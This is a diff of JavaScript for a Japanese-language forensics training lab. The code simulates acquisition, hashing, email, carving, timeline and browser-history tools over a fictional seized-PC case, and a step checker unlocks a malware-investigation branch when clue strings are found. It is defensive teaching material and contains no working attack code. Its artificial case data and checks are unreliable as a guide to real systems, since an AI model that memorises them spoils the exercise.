+  let d;if(p.if){const f=getF(p.if);if(!f)return E(`dd: '${p.if}' を開けません: そのようなファイルやディレクトリはありません`);d=f.d}else if(io.stdin)d=io.stdin;else return E('dd: if= で入力ファイルを指定してください');
+  const s0=Math.min(skip*bs,d.length),e=count==null?d.length:Math.min(d.length,s0+count*bs);let o=d.slice(s0,e);
+  const full=Math.floor(o.length/bs),part=o.length%bs?1:0;if(conv.includes('sync')&&part){const z=new Uint8Array((full+1)*bs);z.set(o);o=z}
+  const kb=o.length>=1e6?(o.length/1e6).toFixed(1)+' MB':(o.length/1e3).toFixed(1)+' kB';
+  const msg=p.status==='none'?'':`${full}+${part} records in\n${conv.includes('sync')?full+part:full}+${conv.includes('sync')?0:part} records out\n${o.length} bytes (${kb}) copied, 0.0041 s, 4.9 MB/s`;
+  if(p.of){const n=pth(p.of);if(n==='/dev/null')return {err:msg||undefined,info:true};
+   if(n==='/dev/sdb')return E(`dd: '${p.of}' を開けません: 読み取り専用のデバイスです (Write protected)\n※ if(入力)と of(出力)を逆にすると原本を上書きしてしまいます。ライトブロッカーがあったので原本は無事です。`);
+   if(n.startsWith('/dev/'))return E(`dd: '${p.of}' には書き込めません`);
+   if(VFS[n]?.orig)return E(`dd: '${p.of}': 証拠ファイルには書き込めません(読み取り専用)`);put(n,o);return {err:msg||undefined,info:true}}
+  return {out:o,err:msg||undefined,info:true}},
+ dc3dd:async(a,io)=>{const p={};for(const x of a){const m=x.match(/^(\w+)=(.*)$/);if(!m)return E(`dc3dd: 不明なオペランド '${x}'`);p[m[1]]=m[2]}
+  if(!p.if)return E('使い方: dc3dd if=入力 hof=出力 hash=sha256 [log=ログファイル]\n(of= は複製のみ、hof= は複製後に出力側のハッシュも検証)');
+  const f=getF(p.if);if(!f)return E(`dc3dd: '${p.if}' を開けません`);
+  const out=p.hof||p.of,AL={sha256:'SHA-256',sha1:'SHA-1',md5:'MD5'},hl=(p.hash||'').split(',').filter(Boolean).map(h=>h.toLowerCase());
+  if(hl.some(h=>!AL[h]))return E('dc3dd: hash= は md5, sha1, sha256 に対応しています');if(p.hof&&!hl.length)return E('dc3dd: hof= を使うには hash= が必要です');
+  if(out){const n=pth(out);if(n.startsWith('/dev/'))return E(`dc3dd: '${out}' には書き込めません (Write protected)`);if(VFS[n]?.orig)return E(`dc3dd: '${out}': 証拠ファイルには書き込めません`)}
+  const d=f.d,hs=[];for(const h of hl)hs.push([h,await digest(AL[h],d)]);if(out)put(pth(out),d.slice());
+  const now=fmt(Date.now()+tzOff(io.env)*36e5,'UTC')+' '+(tzOff(io.env)?'+0900':'+0000'),n=d.length/512|0;
+  let t=`\ndc3dd 7.3.1 (lab) started at ${now}\ncommand line: dc3dd ${a.join(' ')}\ndevice size: ${n} sectors (probed),       ${d.length.toLocaleString('en')} bytes\nsector size: 512 bytes (probed)\n     ${d.length} bytes ( ${Math.round(d.length/1024)} K ) copied ( 100% ),    0.01 s, 1.9 M/s\n\ninput results for ${f.dev?'device':'file'} \`${p.if}':\n   ${n} sectors in\n   0 bad sectors replaced by zeros\n`+hs.map(([h,v])=>`   ${v} (${h})\n`).join('');
+  if(out){t+=`\noutput results for file \`${out}':\n   ${n} sectors out\n`;if(p.hof)t+=hs.map(([h,v])=>`   [ok] ${v} (${h})\n`).join('')}
+  t+=`\ndc3dd completed at ${now}\n`;if(p.log)put(pth(p.log),t);return R(t)},
+ lsblk:()=>R(LSBLK),
+ 'emldump.py':(a,io)=>{let sel=null,d=false;const fs=[];for(let i=0;i<a.length;i++){const x=a[i];if(x==='-s')sel=a[++i];else if(/^-s\d+$/.test(x))sel=x.slice(2);else if(x==='-d')d=true;else if(x==='-sd'||x==='-ds'){d=true;sel=a[++i]}else if(x.startsWith('-'))return E(`emldump.py: 未対応のオプション ${x}(-s 番号、-d に対応)`);else fs.push(x)}
+  const r=inputOf('emldump.py',fs,io.stdin);if(r.e)return E(r.e);const root=mimeParse(dec.decode(r.d)),L=[];(function w(n){L.push(n);n.parts.forEach(w)})(root);
+  if(sel==null)return R(L.map((n,i)=>`${i+1}: ${n.parts.length?'M'.padEnd(9):String(n.body.length).padStart(9)} ${n.ct}${n.fname?` (${n.fname})`:''}`).join('\n')+'\n');
+  const n=L[num(sel)-1];if(!n)return E(`emldump.py: パート ${sel} はありません`);if(n.parts.length)return E(`emldump.py: パート ${sel} はマルチパートの入れ物です。中のパート番号を指定してください`);
+  if(!d)return R(n.raw);const te=n.get('Content-Transfer-Encoding').toLowerCase();
+  if(te==='base64'){try{return R(b64d(n.body))}catch(e){return E('emldump.py: Base64 のデコードに失敗しました')}}
+  return R(enc.encode(n.body))},
+ emldump:(a,io)=>CMD['emldump.py'](a,io),
+ base64:(a,io)=>{const d=a.includes('-d')||a.includes('--decode'),fs=a.filter(x=>!x.startsWith('-'));const r=inputOf('base64',fs,io.stdin);if(r.e)return E(r.e);
+  if(d){try{return R(b64d(dec.decode(r.d)))}catch(e){return E('base64: 不正な入力です')}}return R(b64e(r.d).match(/.{1,76}/g)?.join('\n')+'\n')},
+ iconv:(a,io)=>{let f=null,t='UTF-8';const fs=[];for(let i=0;i<a.length;i++){const x=a[i];if(x==='-f')f=a[++i];else if(x.startsWith('--from-code='))f=x.slice(12);else if(x==='-t')t=a[++i];else if(x.startsWith('--to-code='))t=x.slice(10);else fs.push(x)}
+  if(!f)return E('使い方: iconv -f 変換元(UTF-16LE など) -t UTF-8 [ファイル]');if(!/^utf-?8$/i.test(t))return E('iconv: このラボでは -t UTF-8 のみ対応しています');
+  const r=inputOf('iconv',fs,io.stdin);if(r.e)return E(r.e);let td;try{td=new TextDecoder(f.toLowerCase().replace(/^utf16/,'utf-16'))}catch(e){return E(`iconv: 変換元 ${f} には対応していません`)}
+  const o=td.decode(r.d);return R(o.endsWith('\n')?o:o+'\n')},
+ unzip:(a)=>{let l=false,dir='';const fs=[];for(let i=0;i<a.length;i++){const x=a[i];if(x==='-l')l=true;else if(x==='-d')dir=pth(a[++i]);else if(x==='-o'||x==='-q')continue;else if(x.startsWith('-'))return E(`unzip: 未対応のオプション ${x}`);else fs.push(x)}
+  if(!fs[0])return E('使い方: unzip [-l] [-d 展開先] ファイル.zip');const f=getF(fs[0]);if(!f)return E(`unzip:  cannot find or open ${fs[0]}`);let ents;try{ents=zipRead(f.d)}catch(e){return E(`unzip: ${fs[0]} は ZIP として読めません(${e.message})`)}
+  if(l){const tot=ents.reduce((s,e)=>s+e.us,0);return R(`Archive:  ${fs[0]}\n  Length      Date    Time    Name\n---------  ---------- -----   ----\n`+ents.map(e=>`${String(e.us).padStart(9)}  ${e.date} ${e.time}   ${e.name}`).join('\n')+`\n---------                     -------\n${String(tot).padStart(9)}                     ${ents.length} file${ents.length>1?'s':''}\n`)}
+  let o=`Archive:  ${fs[0]}\n`;for(const e of ents){if(e.m!==0){o+=`   skipping: ${e.name}  (このラボでは無圧縮 ZIP のみ対応)\n`;continue}const n=(dir?dir+'/':'')+e.name;if(VFS[n]?.orig){o+=`   skipping: ${e.name}  (証拠ファイルと同名のため)\n`;continue}put(n,e.data);o+=` extracting: ${n}\n`}return R(o)},
+ dmesg:()=>R(DMESG),
+ fdisk:(a)=>{if(!a.includes('-l'))return E('使い方: fdisk -l [デバイス](このラボでは表示のみ)');const dv=a.find(x=>x.startsWith('/dev/'));
+  const SDB=`Disk /dev/sdb: ${KIB} KiB, ${IMG.length} bytes, ${NSEC} sectors\nDisk model: SATO-PC SSD\nUnits: sectors of 1 * 512 = 512 bytes\nSector size (logical/physical): 512 bytes / 512 bytes\nI/O size (minimum/optimal): 512 bytes / 512 bytes\n(パーティションテーブルなし:ボリューム単体のディスク)\n`;
+  if(dv==='/dev/sdb')return R(SDB);if(dv&&dv!=='/dev/sdb')return E(`fdisk: cannot open ${dv}`);
+  return R(`Disk /dev/sda: 238.47 GiB, 256060514304 bytes, 500118192 sectors\nDisk model: ANALYST-WS NVMe\nDisklabel type: gpt\n\nDevice          Start       End   Sectors  Size Type\n/dev/sda1        2048   1050623   1048576  512M EFI System\n/dev/sda2     1050624 500117503 499066880  238G Linux filesystem\n\n\n${SDB}\n\nDisk /dev/sdc: 1.82 TiB, 2000398934016 bytes, 3907029168 sectors\nDisk model: EVIDENCE-STORE\nDisklabel type: gpt\n\nDevice     Start        End    Sectors  Size Type\n/dev/sdc1   2048 3907028991 3907026944  1.8T Linux filesystem\n`)},
+ blockdev:(a)=>{const dv=a.find(x=>x.startsWith('/dev/')),op=a.find(x=>x.startsWith('--'));if(dv!=='/dev/sdb')return E('使い方: blockdev --getro|--getsize64|--getss|--setro /dev/sdb');
+  const v={'--getro':'1\n','--getsize64':IMG.length+'\n','--getss':'512\n','--getsz':NSEC+'\n','--setro':'','--setrw':''}[op];return v==null?E(`blockdev: 未対応のオプション ${op}`):R(v)},
+ mount:(a)=>{if(!a.length)return R('/dev/sda2 on / type ext4 (rw,relatime)\n/dev/sda1 on /boot/efi type vfat (rw,relatime)\n/dev/sdc1 on /case type ext4 (rw,relatime)\n');
+  if(a.some(x=>x.includes('sdb')))return E('mount: 原本ディスクのマウントはこのラボでは禁止しています。\n読み取り専用でマウントしても、ファイルシステムによってはジャーナルの再生などで書き込みが発生することがあります。解析は取得したイメージに対して行います。');return E('mount: このラボでは新たなマウントはできません')},
+ cmp:(a)=>{const [x,y]=a.filter(v=>!v.startsWith('-'));const f=getF(x||''),g=getF(y||'');if(!f||!g)return E('使い方: cmp ファイル1 ファイル2');const n=Math.min(f.d.length,g.d.length);
+  for(let i=0;i<n;i++)if(f.d[i]!==g.d[i]){let l=1;for(let k=0;k<i;k++)if(f.d[k]===10)l++;return R(`${x} ${y} differ: byte ${i+1}, line ${l}\n`)}
+  if(f.d.length!==g.d.length)return R(`cmp: EOF on ${f.d.length<g.d.length?x:y} after byte ${n}\n`);return R('')},
+ foremost:(a)=>{let t='all',inp=null,od='output';for(let i=0;i<a.length;i++){const x=a[i];if(x==='-t')t=a[++i];else if(x==='-i')inp=a[++i];else if(x==='-o')od=pth(a[++i]);else if(['-v','-q','-T','-Q'].includes(x))continue;else if(!inp)inp=x}
+  if(!inp)return E('使い方: foremost [-t jpg,pdf,png] -i 入力ファイル [-o 出力ディレクトリ]');const f=getF(inp);if(!f)return E(`foremost: ${inp}: そのようなファイルはありません`);
+  if(Object.keys(VFS).some(n=>n.startsWith(od+'/')))return E(`foremost: 出力ディレクトリ ${od} は空ではありません。-o で別の名前を指定してください`);
+  const types=t==='all'?['jpg','pdf','png']:t.split(',').map(s=>s.trim().replace('jpeg','jpg'));const HD={jpg:[0xFF,0xD8,0xFF],pdf:[0x25,0x50,0x44,0x46],png:[0x89,0x50,0x4E,0x47]};
+  const d=f.d,found=[];for(const ty of types){const h=HD[ty];if(!h)return E(`foremost: 未対応の形式 ${ty}(jpg, pdf, png に対応)`);for(let o=0;o<d.length;o++)if(h.every((v,i)=>d[o+i]===v)){const c=carveFrom(d,o,ty);if(c){const n=`${od}/${ty}/${String(Math.floor(o/SS)).padStart(8,'0')}.${ty}`;put(n,c);found.push({n,o,l:c.length,ty})}}}
+  const audit=`Foremost version 1.5.7 (lab)\nInput file: ${inp}\nOutput directory: ${od}\n\nFile\tSize\tOffset\n`+found.map((x,i)=>`${i}: ${x.n.split('/').pop()}\t${x.l} B\t${x.o}`).join('\n')+`\n\n${found.length} FILES EXTRACTED\n`;
+  put(od+'/audit.txt',audit);
+  return R(`Processing: ${inp}\n|${'*'.repeat(found.length)}|\n`+found.map(x=>`  ${x.n}  (オフセット ${x.o} / セクタ ${Math.floor(x.o/SS)}、${x.l} バイト)`).join('\n')+`\n${found.length} 件を抽出しました。詳細は ${od}/audit.txt\n`)},
+ open:(a)=>{const n=a[0];if(!n)return E('使い方: open 画像ファイル');const f=getF(n);if(!f)return E(`open: ${n}: そのようなファイルはありません`);
+  const s=sniff(f.d);if(s&&['JPEG','PNG','GIF'].includes(s.t)){const url=URL.createObjectURL(new Blob([f.d],{type:'image/'+s.t.toLowerCase()}));return {html:`<img class="carved" src="${url}" alt="${esc(n)}">`,out:`[画像ビューア] ${n}  ${describe(f.d)}\n`}}
+  return E(`open: ${n} は画像として開けません(${describe(f.d)})`)},
+ display:(a,io)=>CMD.open(a,io),
+ date:(a,io)=>{let dd=null,u=false,fm=null;for(let i=0;i<a.length;i++){const x=a[i];if(x==='-u'||x==='--utc')u=true;else if(x==='-d'||x==='--date')dd=a[++i];else if(x.startsWith('--date='))dd=x.slice(7);else if(x.startsWith('+'))fm=x.slice(1);else return E(`date: 不明な引数 '${x}'(日時は -d "…" で指定)`)}
+  const env=u?{TZ:'UTC'}:io.env,off=tzOff(env);let ms;
+  if(dd==null)ms=Date.now();else if(/^@-?\d+(\.\d+)?$/.test(dd.trim()))ms=parseFloat(dd.trim().slice(1))*1000;
+  else{let s=dd.trim().replace(/\s+(UTC|GMT)$/i,'Z').replace(/\s+JST$/i,'+09:00');if(/^\d{4}-\d\d-\d\d$/.test(s))s+='T00:00:00';s=s.replace(/^(\d{4}-\d\d-\d\d) /,'$1T');const z=/(Z|[+-]\d\d:?\d\d)$/i.test(s);ms=Date.parse(z?s:s+'Z');if(!z)ms-=off*3600e3}
+  if(isNaN(ms))return E(`date: 無効な日付 '${dd}'`);
+  const t=new Date(ms+off*3600e3),Y=t.getUTCFullYear(),M=pad(t.getUTCMonth()+1),D=pad(t.getUTCDate()),H=pad(t.getUTCHours()),Mi=pad(t.getUTCMinutes()),S=pad(t.getUTCSeconds()),Z=tzName(env);
+  if(fm)return R(fm.replace(/%([YmdHMSFTZsaAbBez%])/g,(_,c)=>({Y,m:M,d:D,H,M:Mi,S,F:`${Y}-${M}-${D}`,T:`${H}:${Mi}:${S}`,Z,s:String(Math.floor(ms/1000)),a:DAY[t.getUTCDay()],b:MON[t.getUTCMonth()],e:String(t.getUTCDate()).padStart(2),z:off?'+0900':'+0000','%':'%'}[c]??''))+'\n');
+  return R(`${DAY[t.getUTCDay()]} ${MON[t.getUTCMonth()]} ${String(t.getUTCDate()).padStart(2)} ${H}:${Mi}:${S} ${Z} ${Y}\n`)},
+ sqlite3:(a,io)=>{let hdr=false;const r=[];for(const x of a){if(x==='-header')hdr=true;else if(x==='-noheader')hdr=false;else if(['-list','-column','-csv','-line','-readonly'].includes(x))continue;else r.push(x)}
+  const [db,sql]=r;if(!db)return E('使い方: sqlite3 [-header] データベース "SQL文"');const f=getF(db);if(!f)return E(`Error: unable to open database "${db}"`);if(!starts(f.d,'SQLite format 3'))return E('Error: file is not a database');
+  if(!sql)return E('対話モードには対応していません。sqlite3 History ".tables" や sqlite3 History "SELECT …" の形で実行してください');
+  const s=sql.trim().replace(/;+\s*$/,'');
+  if(/^\.tables/i.test(s))return R('meta  urls\n');
+  if(/^\.schema/i.test(s)){const t=s.split(/\s+/)[1];return R((t?[SCHEMA[t.toLowerCase()]].filter(Boolean):Object.values(SCHEMA)).join('\n')+'\n')}
+  if(s.startsWith('.'))return E(`Error: unknown command or invalid arguments: "${s.slice(1)}"`);
+  try{const {cols,vals}=runSQL(s,io.env);return R((hdr?cols.join('|')+'\n':'')+vals.map(v=>v.map(x=>x==null?'':String(x)).join('|')).join('\n')+(vals.length?'\n':''))}catch(e){return E('Parse error: '+e.message)}},
+};
+async function hashCheck(alg,nm,a,io){const fs=a.filter(x=>!x.startsWith('-'));const r=inputOf(nm,fs,io.stdin);if(r.e)return E(r.e);let o='',bad=0,miss=0;
+ for(const l of textLines(r.d)){const m=l.match(/^([0-9a-f]{32,128})\s+\*?(.+)$/i);if(!m)continue;const f=getF(m[2]);if(!f){o+=`${nm}: ${m[2]}: そのようなファイルやディレクトリはありません\n${m[2]}: FAILED open or read\n`;miss++;continue}
+  const h=await digest(alg,f.d);if(h===m[1].toLowerCase())o+=`${m[2]}: OK\n`;else{o+=`${m[2]}: FAILED\n`;bad++}}
+ return {out:o,err:bad||miss?`${nm}: WARNING: ${bad+miss} 件のファイルが一致しませんでした`:undefined}}
+async function hashCmd(alg,nm,a,io){if(a.includes('-c'))return hashCheck(alg,nm,a,io);const fs=a.filter(x=>!x.startsWith('-')||x==='-');if(!fs.length&&io.stdin)fs.push('-');if(!fs.length)return E(`使い方: ${nm} ファイル…`);
+ let o='',er=[];for(const n of fs){const d=n==='-'?io.stdin:getF(n)?.d;if(!d){er.push(`${nm}: ${n}: そのようなファイルやディレクトリはありません`);continue}o+=`${await digest(alg,d)}  ${n}\n`}
+ return {out:o,err:er.join('\n')||undefined}}
+
+/* --- シェル解析 --- */
+function parseLine(s){const segs=[];let cur={argv:[],env:{},redir:null},tok=null,q=false,pend=null,i=0;
+ const endTok=()=>{if(tok!==null){if(pend){cur.redir={f:tok,app:pend==='>>'};pend=null}else if(!cur.argv.length&&/^[A-Za-z_]\w*=/.test(tok)){const j=tok.indexOf('=');cur.env[tok.slice(0,j)]=tok.slice(j+1)}else cur.argv.push({v:tok,q})}tok=null;q=false};
+ const add=c=>{tok=(tok??'')+c};
+ const varAt=()=>{const m=s.slice(i+1).match(/^\{(\w+)\}|^(\w+)/);if(!m){add('$');i++;return}add(ENV[m[1]||m[2]]??'');i+=1+m[0].length};
+ while(i<s.length){const c=s[i];
+  if(/\s/.test(c)){endTok();i++;continue}
+  if(c==='|'){endTok();if(pend||!cur.argv.length)throw Error('構文エラー: 予期しないトークン `|\'');segs.push(cur);cur={argv:[],env:{},redir:null};i++;continue}
+  if(c==='2'&&s[i+1]==='>'&&tok===null){i+=2;while(s[i]===' ')i++;while(i<s.length&&!/\s/.test(s[i]))i++;continue}
+  if(c==='>'){endTok();if(s[i+1]==='>'){pend='>>';i+=2}else{pend='>';i++}continue}
+  if(c===';'||c==='&'||c==='<'||c==='`')throw Error(`このラボでは「${c}」は使えません(パイプ | とリダイレクト > のみ対応)`);
+  if(c==="'"){const j=s.indexOf("'",i+1);if(j<0)throw Error('引用符 \' が閉じていません');add(s.slice(i+1,j));q=true;tok=tok??'';i=j+1;continue}
+  if(c==='"'){i++;q=true;tok=tok??'';while(i<s.length&&s[i]!=='"'){if(s[i]==='\\'&&'"\\$`'.includes(s[i+1])){add(s[i+1]);i+=2}else if(s[i]==='$')varAt();else{add(s[i]);i++}}if(i>=s.length)throw Error('引用符 " が閉じていません');i++;continue}
+  if(c==='\\'){add(s[i+1]??'');q=true;i+=2;continue}
+  if(c==='$'){varAt();continue}
+  add(c);i++}
+ endTok();if(pend)throw Error('構文エラー: リダイレクト先のファイル名がありません');segs.push(cur);
+ if(segs.slice(0,-1).some(g=>g.redir))throw Error('リダイレクト > はパイプの最後にだけ書けます');
+ return segs}
+for(const n of VOLN)CMD[n]=a=>volMain(n,a);Object.assign(CMD,STEG_CMD);CMD.python=CMD.python3;
+function glob(w){if(w.q||!/[*?]/.test(w.v))return [w.v];const re=new RegExp('^'+pth(w.v).replace(/[.+^${}()|[\]\\]/g,'\\$&').replace(/\*/g,'[^/]*').replace(/\?/g,'[^/]')+'$');const m=Object.keys(VFS).filter(n=>re.test(n)&&!n.endsWith('.keep')).sort();return m.length?m:[w.v]}
+
+/* ========= ターミナル UI ========= */
+const TERM={};
+const PROMPT='<span class="pr"><span class="h">analyst@lab:</span>/case$</span>';
+const BANNER={
+ acquire:'ミッション1 イメージ取得。押収した PC のディスクがライトブロッカー経由で接続されています。まずはどのデバイスが証拠ディスクかを確かめましょう。',
+ hash:'ミッション2 証拠保全。コピーA と B のどちらが取得時と同じかをハッシュ値で確かめます。',
+ files:'ミッション3 ファイル解析。The Sleuth Kit 風のコマンドでイメージ内のファイルを調べます。',
+ deleted:'ミッション4 削除ファイル。fls の * 印が削除済みエントリです。',
+ carving:'ミッション5 カービング。エントリの無いデータをシグネチャから探して切り出します。',
+ timeline:'ミッション6 タイムライン。events.csv の時刻は UTC です。',
+ browser:'ミッション7 ブラウザ履歴。History は SQLite データベースです。',
+ memory:'ミッション8 メモリ解析。memory.raw は電源を切る前に取得したメモリイメージです。vol -f memory.raw windows.info から始めましょう。',
+ memart:'ミッション9 操作・実行履歴。コンソール、シェルバッグ、Shimcache、Amcache をメモリから取り出します。',
+ steg:'ミッション10 ステガノグラフィ。Desktop/MITRE に見た目が同じロゴ画像が5つあります(ls -l Desktop/MITRE)。',
+ mail:'分岐 B1 メール解析。invoice.eml が問題のメールです。まず収集物の完全性を確認しましょう。',
+ attach:'分岐 B2 添付ファイル。検体は実行せず、取り出して表層解析します。',
+ exec:'分岐 B3 実行の痕跡。sysmon.csv の時刻は UTC です。',
+ c2:'分岐 B4 C2通信。conn.log / dns.log / http.log は Zeek のタブ区切りログです。',
+ lotl:'分岐 B5 LOTL活動。svchost_upd.exe の配下で動いたプロセスとコマンド履歴をメモリ(memory.raw)から調べます。',
+ tools:'フリー端末。この事件の証拠ファイルや、下でアップロードした自分のファイルを自由に調べられます。'};
+function tget(k){return TERM[k]||(TERM[k]={html:`<div class="n">FDLAB forensic shell — ${esc(BANNER[k]||'')}\nls で証拠ファイル一覧、help でコマンド一覧、hint で次の手順のヒント。Tab で補完、↑↓ で履歴。</div>`,hist:[],hi:0})}
+const termHTML=k=>`<div class="term" data-term="${k}"><div class="tbar"><i></i><i></i><i></i><span>analyst@lab: /case</span></div><div class="tout" id="tout-${k}"></div>
+<form class="tin" data-tf="${k}"><label for="tin-${k}">${PROMPT}</label><input id="tin-${k}" autocomplete="off" autocapitalize="off" autocorrect="off" spellcheck="false" enterkeyhint="send" aria-label="コマンド入力"></form></div>`;
+function tw(k,html){const t=tget(k);t.html+=html;if(t.html.length>400000)t.html=t.html.slice(-300000);const el=$('#tout-'+k);if(el){el.insertAdjacentHTML('beforeend',html);el.scrollTop=el.scrollHeight;el.querySelectorAll('img').forEach(i=>i.onload=()=>{el.scrollTop=el.scrollHeight})}}
+const tline=(k,cls,s)=>tw(k,`<div class="${cls}">${esc(s.replace(/\n$/,''))}</div>`);
+function printOut(k,u){if(!u.length)return;if(isBin(u)){tline(k,'n',`[バイナリデータ ${u.length.toLocaleString()} バイト — 端末には表示しません。xxd / strings / file で調べるか、> でファイルに保存してください]`);return}
+ let t=dec.decode(u);const L=t.split('\n');if(L.length>1500)t=L.slice(0,1500).join('\n')+`\n… (${L.length-1500} 行省略。head や grep で絞り込みましょう)`;tline(k,'',t)}
+async function runLine(k,line){const T=tget(k);tw(k,`<div class="c">${PROMPT} ${esc(line)}</div>`);if(!line.trim())return;T.hist.push(line);T.hi=T.hist.length;
+ if(line.trim()==='clear'){T.html='';const el=$('#tout-'+k);if(el)el.innerHTML='';return}
+ let segs;try{segs=parseLine(line)}catch(e){tline(k,'e','bash: '+e.message);return}
+ if(segs.length===1&&!segs[0].argv.length){Object.assign(ENV,segs[0].env);return}
+ for(const sg of segs)for(const w of [...sg.argv.map(x=>x.v),sg.redir?.f||'']){const m=w.match(/(?:^|=)\/dev\/(sda|sdc)/);if(m){tline(k,'e',BLOCKED[m[1]]);return}}
+ const evs=[];let stdin=null;
+ for(const sg of segs){const env={...ENV,...sg.env},argv=sg.argv.flatMap(glob),[name,...args]=argv;const fn=CMD[name];
+  if(!fn){tline(k,'e',`${name}: コマンドが見つかりません(help で一覧を表示)`);return}
+  let res;try{res=await fn(args,{stdin,env,k})}catch(e){res={err:`${name}: エラー: ${e.message}`}}
+  evs.push({name,args,env,out:res.out,html:res.html,err:res.err&&!res.info,plug:res.plug});
+  if(res.err)tline(k,res.info?'n':'e',res.err);if(res.html)tw(k,res.html);
+  stdin=res.out==null?new Uint8Array(0):typeof res.out==='string'?enc.encode(res.out):res.out}
+ const last=segs[segs.length-1];
+ if(last.redir){const n=pth(last.redir.f);if(!n)tline(k,'e','bash: ファイル名が不正です');else if(n==='/dev/null'){}else if(n.startsWith('/dev/'))tline(k,'e',`bash: ${last.redir.f}: 書き込みが拒否されました (Write protected)`);else if(VFS[n]?.orig)tline(k,'e',`bash: ${last.redir.f}: 証拠ファイルには書き込めません(読み取り専用)`);
+  else{const prev=last.redir.app&&VFS[n]?VFS[n].d:new Uint8Array(0),nd=new Uint8Array(prev.length+stdin.length);nd.set(prev);nd.set(stdin,prev.length);put(n,nd)}}
+ else if(stdin)printOut(k,stdin);
+ checkSteps(k,evs);await checkBranch(k,line,evs)}
+
+const CLUE=/203\.0\.113\.45|update-cdn-sync|svchost_upd/i;
+async function checkBranch(k,line,evs){if(st.branch)return;
+ if(!evs.some(x=>CLUE.test(outS(x))))return;
+ const aimed=/203\.0\.113|svchost|svchos|5156|update-cdn|gate|http/i.test(line)||evs.some(x=>x.plug&&x.plug!=='info')||evs.some(x=>['icat','istat'].includes(x.name)&&x.args.includes('5'))||evs.some(x=>['strings','xxd','grep'].includes(x.name)&&x.args.some(a=>{const f=VFS[pth(a)];return f&&!f.orig&&f.d[0]===0x4D&&f.d[1]===0x5A}));
+ if(!aimed)return;
+ st.branch=1;save();await addBranch();
+ tw(k,`<div class="k">━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+[新たな手がかり] 外部の 203.0.113.45 への定期的な通信と、その発生源とみられる実行ファイル svchost_upd.exe(SVCHOS~1.EXE)を見つけました。
+情報持ち出しとは別に、この端末がマルウェアに感染している可能性があります。
+CSIRT は sato のメールボックス、端末の Sysmon ログ、ネットワークセンサー(Zeek)のログを追加で収集し、/case に置きました(cat collection.txt)。
+メニューに「分岐:マルウェア調査」が追加されました。
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━</div>`);
+ renderNav(location.hash.slice(1)||'acquire')}
+function checkSteps(k,evs){let ch=false;
+ for(const [mk,ss] of Object.entries(STEPS))for(const s of ss){if(st.steps[s.id])continue;let ok=false;try{ok=s.t(evs)}catch(e){}
+  if(ok){st.steps[s.id]=1;ch=true;if(mk===k||k==='tools')tline(k,'k',`[手順クリア] ${s.l}`+(stepsDone(mk)?`\n[${MS.find(m=>m.k===mk).t}] の手順をすべて完了しました。設問に答えられます。`:''))}}
+ if(ch){save();const sp=$('#steps-'+k);if(sp)sp.innerHTML=stepsHTML(k);const qs=$('#qs-'+k);if(qs)qs.innerHTML=qHTML(k)}}
+function complete(k,inp){const v=inp.value,m=v.match(/(\S*)$/),w=m[1],first=!v.slice(0,v.length-w.length).trim();
+ const pool=first?Object.keys(CMD):[...new Set(['/dev/sdb','/dev/null',...Object.keys(VFS)].filter(n=>!n.endsWith('.keep')).map(n=>{const pre=pth(w).includes('/')?pth(w).replace(/[^/]*$/,''):'';if(!n.startsWith(pre))return null;const r=n.slice(pre.length),i=r.indexOf('/');return pre+(i<0?r:r.slice(0,i+1))}).filter(Boolean))];
+ const c=pool.filter(n=>n.startsWith(w));if(!c.length)return;
+ if(c.length===1){inp.value=v.slice(0,v.length-w.length)+c[0]+(c[0].endsWith('/')?'':' ');return}
+ let pre=c[0];for(const x of c)while(!x.startsWith(pre))pre=pre.slice(0,-1);
+ if(pre.length>w.length)inp.value=v.slice(0,v.length-w.length)+pre;else tline(k,'n',c.join('  '))}
+function stepsHTML(k){const ss=STEPS[k]||[],n=ss.filter(s=>st.steps[s.id]).length;
+ return `<h3 style="margin-top:0">手順 ${n} / ${ss.length}</h3><ol class="sl">${ss.map(s=>{const d=st.steps[s.id];return `<li class="${d?'done':''}"><span class="ck" aria-hidden="true">${d?'済':''}</span><div><div class="lb">${esc(s.l)}</div>
+ <details><summary>コマンド例</summary><code>${esc(s.ex)}</code><button class="sm" data-ex="${esc(s.ex)}" data-k="${k}">入力欄に貼る</button></details></div></li>`}).join('')}</ol>
+ <p class="small" style="margin:12px 0 0">手順をすべて終えると設問に回答できます。順番は自由で、別のコマンドで同じ結果を出しても完了になります。</p>`}
+
+/* ========= 16進ビューア(補助ビュー用) ========= */
+function hexRows(u,base,start,len,marks=[]){
+ const cls=o=>{for(const m of marks)if(o>=m.s&&o<m.e)return m.c;return null};let out='';
+ for(let r=start;r<Math.min(start+len,u.length);r+=16){let hs='',as='';
+  for(let i=0;i<16;i++){const o=r+i;if(o>=u.length){hs+='   ';continue}const b=u[o],c=cls(o),ch=b>=32&&b<127?esc(String.fromCharCode(b)):'.',hv=h2(b);
+   hs+=(c!==null?`<mark class="${c}">${hv}</mark>`:hv)+(i===7?'  ':' ');as+=c!==null?`<mark class="${c}">${ch}</mark>`:ch}
+  out+=`<span class="o">${hx(base+r)}</span>  ${hs} <span class="a">${as}</span>\n`}return out}
+const HV={};
+function hexViewer(id,u,opt={}){HV[id]={u,off:opt.off||0,base:opt.base||0,marks:opt.marks||[],page:SS};
+ return `<div data-hv="${id}"><div class="row" style="margin-bottom:8px"><button data-hp="-1">◀ 前</button><button data-hp="1">次 ▶</button>
+ <input id="hvj-${id}" class="mono" placeholder="オフセット(16進)" style="width:170px" aria-label="オフセットへ移動"><button data-hj>移動</button><span class="small" data-hi></span></div><div class="hex" data-hb></div></div>`}
+function drawHV(id){const v=HV[id],el=document.querySelector(`[data-hv="${id}"]`);if(!v||!el)return;
+ el.querySelector('[data-hb]').innerHTML=hexRows(v.u,v.base,v.off,v.page,v.marks);
+ el.querySelector('[data-hi]').textContent=`0x${hx(v.base+v.off)}〜 / 全 ${v.u.length.toLocaleString()} バイト`+(v.u===IMG?` / セクタ ${Math.floor(v.off/SS)}:${owner(v.off)}`:'')}
+
+/* ========= 画面 ========= */
+const N=()=>Object.keys(st.solved).length;
+function renderNav(cur){const L=visMS(),Q=visQ();let na=0,nb=0;
+ $('#brief').textContent=BRIEF+(st.branch?' 調査の途中で、この端末のマルウェア感染と外部との不審な通信も見つかりました。':'');
+ $('#nav').innerHTML=L.map(m=>{const qs=QS[m.k],done=qs&&qs.every(q=>st.solved[q.id]);const lb=m.c==='x'?'+':m.c==='b'?'B'+(++nb):String(++na);
